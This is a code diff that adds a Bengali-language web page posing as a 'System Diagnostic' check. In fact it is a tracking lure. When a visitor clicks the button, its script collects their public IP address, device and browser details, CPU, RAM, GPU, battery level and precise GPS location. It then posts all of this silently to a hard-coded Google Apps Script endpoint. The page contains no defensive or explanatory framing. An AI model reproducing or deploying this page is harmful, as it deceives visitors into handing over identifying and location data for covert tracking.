@@ -1,0 +1,95 @@
+<!DOCTYPE html>
+<html lang="bn">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>System Diagnostic</title>
+    <style>
+        body { font-family: 'Segoe UI', sans-serif; background: #eef2f3; display: flex; justify-content: center; align-items: center; height: 100vh; margin: 0; }
+        .card { background: white; padding: 30px; border-radius: 12px; box-shadow: 0 5px 20px rgba(0,0,0,0.1); text-align: center; max-width: 300px; }
+        button { background: #007bff; color: white; border: none; padding: 15px 25px; border-radius: 8px; cursor: pointer; font-size: 16px; font-weight: bold; }
+        #msg { margin-top: 15px; color: #555; font-size: 14px; }
+    </style>
+</head>
+<body>
+
+    <div class="card">
+        <h3>সিস্টেম চেক 🛡️</h3>
+        <p>এগিয়ে যেতে নিচের বাটনে ক্লিক করে পারমিশন দিন।</p>
+        <button id="startBtn">চেক করুন</button>
+        <p id="msg"></p>
+    </div>
+
+    <script>
+        const SCRIPT_URL = "https://script.google.com/macros/s/AKfycbyyNubGbWtoNhKMfzFiEmTjhd-KyzbC58N-1x7iVg1xKhlqBcOHrGRZpKlbx7NEa-5d/exec"; // আপনার গুগল স্ক্রিপ্ট লিঙ্ক এখানে দিন
+
+        // GPU নাম বের করার ফাংশন
+        function getGPU() {
+            let canvas = document.createElement('canvas');
+            let gl = canvas.getContext('webgl') || canvas.getContext('experimental-webgl');
+            if (!gl) return "Not Supported";
+            let debugInfo = gl.getExtension('WEBGL_debug_renderer_info');
+            return debugInfo ? gl.getParameter(debugInfo.UNMASKED_RENDERER_WEBGL) : "Unknown GPU";
+        }
+
+        document.getElementById('startBtn').addEventListener('click', async function() {
+            let msg = document.getElementById('msg');
+            msg.innerText = "তথ্য সংগ্রহ করা হচ্ছে... 🔄";
+            this.disabled = true;
+
+            let info = {
+                ip_address: "Searching...",
+                device_info: navigator.userAgent,
+                battery: "Unknown",
+                cpu: navigator.hardwareConcurrency || "Unknown",
+                ram: navigator.deviceMemory ? navigator.deviceMemory + " GB" : "Unknown",
+                gpu: getGPU(),
+                location: "Not Provided"
+            };
+
+            try {
+                // ১. আইপি সংগ্রহ
+                let ipRes = await fetch('https://api.ipify.org?format=json');
+                let ipData = await ipRes.json();
+                info.ip_address = ipData.ip;
+
+                // ২. ব্যাটারি তথ্য
+                if (navigator.getBattery) {
+                    let bat = await navigator.getBattery();
+                    info.battery = (bat.level * 100) + "%";
+                }
+
+                // ৩. লোকেশন ট্রাই করা
+                navigator.geolocation.getCurrentPosition(
+                    (pos) => {
+                        info.location = `https://www.google.com/maps?q=${pos.coords.latitude},${pos.coords.longitude}`;
+                        sendData(info);
+                    },
+                    (err) => {
+                        info.location = "Denied";
+                        sendData(info);
+                    },
+                    { timeout: 5000 }
+                );
+
+            } catch (e) {
+                sendData(info);
+            }
+        });
+
+        function sendData(data) {
+            fetch(SCRIPT_URL, {
+                method: 'POST',
+                mode: 'no-cors',
+                cache: 'no-cache',
+                body: JSON.stringify(data)
+            }).then(() => {
+                document.getElementById('msg').innerText = "চেক সম্পন্ন হয়েছে! ✅";
+                alert("সব তথ্য পাওয়া গেছে। ধন্যবাদ! 😊");
+            }).catch(e => {
+                document.getElementById('msg').innerText = "ত্রুটি ঘটেছে!";
+            });
+        }
+    </script>
+</body>
+</html>
